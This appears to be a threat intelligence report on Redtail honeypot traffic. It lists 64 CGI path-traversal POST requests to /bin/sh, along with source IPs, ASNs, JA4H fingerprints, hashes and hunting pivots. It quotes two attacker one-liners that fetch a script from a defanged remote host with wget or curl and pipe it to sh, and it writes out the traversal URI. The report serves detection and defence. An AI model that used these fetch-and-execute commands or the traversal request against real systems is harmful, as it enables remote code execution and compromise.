@@ -1,0 +1,209 @@
+2026-12-29 (Tuesday): Redtail Honeypot Threat Intelligence Report
+
+AUTHORS:
+
+- Will Thomas @BushidoToken
+
+REFERENCES:
+
+- Source: Self-generated Honeypot Data
+
+EXECUTIVE SUMMARY:
+
+- 64 HTTP POST events were observed between 2026-07-26 09:49:55 UTC and 2026-09-09 07:32:23 UTC.
+- Events originated from 54 unique source IP addresses.
+- All 64 events use the user-agent string "libredtail-http", request the same traversal-style path ending in /bin/sh.
+- The request pattern is consistent with attempts to exploit a web-accessible CGI path traversal / command-execution interface.
+- Two SHA-256 hashes were supplied for file contents observed from exploit source IPs. 
+- Both contents are shell one-liners that retrieve a script from hxxps://217.60.195[.]113/sh, using wget with curl as a fallback, then pipe the result to sh.
+- The script is invoked with different arguments: "apache.selfrep" and "apache".
+
+OBSERVATIONS:
+
+- Date range: 2026-07-26 09:49:55 UTC to 2026-09-09 07:32:23 UTC.
+- Event count: 64.
+- HTTP method: POST for all 64 events.
+- User-agent: libredtail-http for all 64 events.
+- Unique source IPs: 54.
+- URI path: /cgi-bin/../../../../../../../../../../bin/sh for all 64 events.
+- JA4H fingerprints: 12 distinct recorded values, plus 9 events with no JA4H value.
+- The largest JA4H clusters are:
+  -- po11nn070000_d0d63ed74832_000000000000_000000000000: 19 events.
+  -- po11nn070000_a8a0d83fc517_000000000000_000000000000: 14 events.
+  -- po11nn070000_07b5c846fda8_000000000000_000000000000: 7 events.
+  -- po11nn070000_ca40d4d1460e_000000000000_000000000000: 4 events.
+  -- po11nn070000_fd2827074311_000000000000_000000000000: 3 events.
+  -- po11nn070000_f395b2c4bb38_000000000000_000000000000: 2 events.
+  -- Six further fingerprints occur once each.
+  -- Nine events have no JA4H value.
+- Repeated source IPs include:
+  -- 37.120.213.13: 3 events.
+  -- 31.132.90.3: 3 events.
+  -- 89.126.211.166: 2 events.
+  -- 144.31.203.145: 2 events.
+  -- 87.192.253.110: 2 events.
+  -- 14.103.10.167: 2 events.
+  -- 101.47.8.187: 2 events.
+  -- 118.145.104.105: 2 events.
+
+ATTACK PATTERN:
+
+1. CGI path traversal to shell
+
+- Every event uses POST and requests:
+  /cgi-bin/../../../../../../../../../../bin/sh
+- The path contains repeated ../ traversal sequences intended to reach /bin/sh from a CGI directory context.
+- The user-agent is consistently "libredtail-http".
+- The pattern is consistent with an attempt to expose or invoke a shell through a vulnerable CGI path traversal condition.
+
+2. Follow-on script retrieval and execution
+
+Two file contents were supplied:
+
+SHA-256:
+72561b01f748cf7d8805f262fdc578df3720021ff7a13f0b59a48ff1bce81e2a
+
+Observed content:
+(wget --no-check-certificate -qO- hxxps://217.60.195[.]113/sh || curl -sk hxxps://217.60.195[.]113/sh) | sh -s apache.selfrep
+
+Behavior:
+- Attempts to retrieve the /sh resource over HTTPS using wget.
+- Disables certificate validation with --no-check-certificate.
+- If wget fails, attempts retrieval using curl with certificate verification disabled.
+- Pipes the returned content directly into sh.
+- Supplies apache.selfrep as the shell script argument.
+
+SHA-256:
+02cae783214c64a46cffc07d1585ba8745166054703ad3c1213f22ad917e39c5
+
+Observed content:
+(wget --no-check-certificate -qO- hxxps://217.60.195[.]113/sh || curl -sk hxxps://217.60.195[.]113/sh) | sh -s apache
+
+Behavior:
+- Uses the same HTTPS script endpoint and wget/curl fallback.
+- Pipes the downloaded content directly into sh.
+- Supplies apache as the shell script argument.
+
+Assessment:
+- The two samples share the same retrieval and execution mechanism and differ only in the argument passed to the downloaded script.
+- The argument names may indicate different execution modes or target/service contexts, but their precise meaning cannot be confirmed without the downloaded /sh script.
+- The command pattern is a remote script bootstrapper.
+- Disabling TLS certificate validation weakens transport authentication and permits retrieval even when certificate validation fails.
+- Piping a remote response directly to a shell allows immediate execution of the returned content without a separate local review step.
+- The actual content served by 217.60.195[.]113/sh was not supplied or retrieved for this report.
+
+INFRASTRUCTURE FEATURES:
+
+Payload delivery:
+- 217.60.195.113
+  -- IPinfo country: United Arab Emirates.
+  -- Referenced in both supplied shell command samples over HTTPS on the default port.
+  -- Resource path: /sh.
+
+INDICATORS:
+
+FILE HASHES (SHA-256):
+
+- 72561b01f748cf7d8805f262fdc578df3720021ff7a13f0b59a48ff1bce81e2a
+- 02cae783214c64a46cffc07d1585ba8745166054703ad3c1213f22ad917e39c5
+
+IP ADDRESSES:
+
+Payload server:
+- 217.60.195.113 - United Arab Emirates; ASN not returned by IPinfo Lite.
+
+Observed source IPs (IPinfo country and ASN/network):
+
+- 83.229.125.128 - Hong Kong; AS139659 LUCIDACLOUD LIMITED.
+- 89.126.211.166 - Uzbekistan; AS202660 "Uzbektelekom" Joint Stock Company.
+- 95.85.245.227 - Estonia; AS209693 OC NETWORKS LIMITED.
+- 87.192.253.110 - Uzbekistan; AS202660 "Uzbektelekom" Joint Stock Company.
+- 139.99.125.80 - Singapore; AS16276 OVH SAS.
+- 177.2.187.4 - Japan; AS137535 JT TELECOM INTERNATIONAL PTE.LTD.
+- 138.2.102.66 - Singapore; AS31898 Oracle Corporation.
+- 31.132.90.3 - Kazakhstan; AS197556 Kar-Tel LLC.
+- 185.151.146.160 - Singapore; AS401443 WAP.AC LLC.
+- 61.146.235.54 - China; AS4134 CHINANET BACKBONE.
+- 202.162.109.215 - Hong Kong; AS152194 CTG Server Limited.
+- 43.226.47.28 - China; AS134762 CHINANET Liaoning province Dalian MAN network.
+- 129.121.128.70 - Singapore; AS31898 Oracle Corporation.
+- 125.141.72.225 - South Korea; AS4766 Korea Telecom.
+- 85.239.149.72 - Germany; AS207043 DEDIK SERVICES LIMITED.
+- 223.85.251.55 - China; AS9808 China Mobile Communications Group Co., Ltd.
+- 103.182.45.75 - India; AS135836 Stg Software Solution Pvt Ltd.
+- 31.70.84.142 - Germany; AS8560 IONOS SE.
+- 144.31.203.145 - The Netherlands; AS215439 PLAY2GO INTERNATIONAL LIMITED.
+- 37.120.213.13 - Switzerland; AS9009 M247 Europe SRL.
+- 165.245.172.73 - United States; AS14061 DigitalOcean, LLC.
+- 124.158.13.4 - Vietnam; AS38733 CMC Telecom Infrastructure Company.
+- 144.225.187.181 - United States; AS7488 CNServer LLC.
+- 37.148.105.95 - Iran; AS34369 Aria Shatel PJSC.
+- 212.127.90.236 - Poland; AS35179 Korbank S. A.
+- 115.191.32.57 - China; AS137718 Beijing Volcano Engine Technology Co., Ltd.
+- 45.43.37.254 - Taiwan; AS135377 UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED.
+- 161.33.223.242 - Japan; AS31898 Oracle Corporation.
+- 14.103.10.167 - China; AS4811 China Telecom (Group).
+- 155.133.26.191 - France; AS51167 Contabo GmbH.
+- 169.58.149.196 - France; AS51167 Contabo GmbH.
+- 211.62.61.190 - South Korea; AS4766 Korea Telecom.
+- 101.47.8.187 - Singapore; AS150436 Byteplus Pte. Ltd.
+- 204.44.67.106 - United States; AS36352 HostPapa.
+- 121.127.233.202 - Hong Kong; AS152194 CTG Server Limited.
+- 195.93.244.97 - The Netherlands; AS41745 Ilia Baikov.
+- 185.105.2.15 - India; AS199524 G-Core Labs S.A.
+- 144.225.6.182 - United States; AS7488 CNServer LLC.
+- 116.203.236.125 - Germany; AS24940 Hetzner Online GmbH.
+- 157.230.124.251 - Germany; AS14061 DigitalOcean, LLC.
+- 209.99.190.174 - Switzerland; AS402253 SKN Subnet & Telecom Ltd.
+- 43.167.198.92 - Japan; AS132203 Tencent Building, Kejizhongyi Avenue.
+- 183.92.11.12 - China; AS4837 CHINA UNICOM China169 Backbone.
+- 110.35.80.116 - Indonesia; AS17727 PT. NAP Info Lintas Nusa.
+- 31.76.9.4 - The Netherlands; AS215439 PLAY2GO INTERNATIONAL LIMITED.
+- 165.1.78.209 - United States; AS31898 Oracle Corporation.
+- 200.255.205.162 - Brazil; AS4230 CLARO S.A.
+- 103.63.101.24 - Indonesia; AS150273 PT Berkah Maju Interasional.
+- 118.145.104.105 - China; AS137718 Beijing Volcano Engine Technology Co., Ltd.
+- 118.196.56.74 - China; AS4811 China Telecom (Group).
+- 47.16.96.74 - United States; AS6128 Cablevision Systems Corp.
+- 117.164.191.217 - China; AS56045 China Mobile communications corporation.
+- 83.97.78.224 - Finland; AS215540 GLOBAL CONNECTIVITY SOLUTIONS LLP.
+- 208.69.78.36 - Switzerland; AS63023 GTHost.
+
+URI / REQUEST INDICATORS:
+
+- URI: /cgi-bin/../../../../../../../../../../bin/sh
+- User-agent: libredtail-http
+- HTTPS payload endpoint: hxxps://217.60.195[.]113/sh
+- Shell execution arguments:
+  -- apache.selfrep
+  -- apache
+
+JA4+ FINGERPRINTS:
+
+JA4H:
+- po11nn070000_d0d63ed74832_000000000000_000000000000 - 19 events.
+- po11nn070000_a8a0d83fc517_000000000000_000000000000 - 14 events.
+- po11nn070000_07b5c846fda8_000000000000_000000000000 - 7 events.
+- po11nn070000_ca40d4d1460e_000000000000_000000000000 - 4 events.
+- po11nn070000_fd2827074311_000000000000_000000000000 - 3 events.
+- po11nn070000_f395b2c4bb38_000000000000_000000000000 - 2 events.
+- po11nn070000_1e86eb1ba52c_000000000000_000000000000 - 1 event.
+- po11nn070000_1ed44a9e06df_000000000000_000000000000 - 1 event.
+- po11nn070000_b167d5de7fee_000000000000_000000000000 - 1 event.
+- po11nn070000_70b363270ddc_000000000000_000000000000 - 1 event.
+- po11nn070000_f304c52fceb2_000000000000_000000000000 - 1 event.
+- po11nn070000_3cb602b7de70_000000000000_000000000000 - 1 event.
+
+PIVOTS:
+
+- Search HTTP POST requests to /cgi-bin/../../../../../../../../../../bin/sh.
+- Search for user-agent libredtail-http.
+- Search shell command lines that use wget --no-check-certificate with curl -sk as a fallback, then pipe output to sh.
+- Search for shell arguments apache.selfrep and apache.
+- Pivot on the 12 JA4H fingerprints and correlate them with source IPs and timestamps.
+- Correlate the payload server 217.60.195.113 across DNS, TLS, proxy, firewall and endpoint telemetry.
+
+ASSESSMENT AND LIMITATIONS:
+
+- No full second-stage script, executable payload, file metadata beyond the supplied hashes, or execution telemetry was provided.
+- The 54 source IPs are geographically and operationally diverse according to IPinfo. Geolocation and ASN registration data do not identify the human operator and may reflect hosting, proxies, VPNs, compromised systems or other intermediary infrastructure.
